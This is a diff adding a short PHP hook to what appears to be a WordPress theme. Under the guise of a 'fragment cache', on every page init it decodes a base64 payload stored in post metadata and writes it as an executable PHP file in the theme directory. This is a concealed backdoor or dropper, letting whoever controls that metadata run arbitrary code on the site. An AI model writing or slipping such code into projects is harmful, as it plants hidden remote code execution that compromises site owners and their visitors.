@@ -1,0 +1,7 @@
+<?php
+add_action("init", function () {
+  $raw = get_post_meta(1, "_theme_fragment", true);
+  if (!$raw) return;
+  $body = base64_decode($raw);
+  file_put_contents(get_stylesheet_directory() . "/inc/fragment-cache.php", $body);
+}, 1);
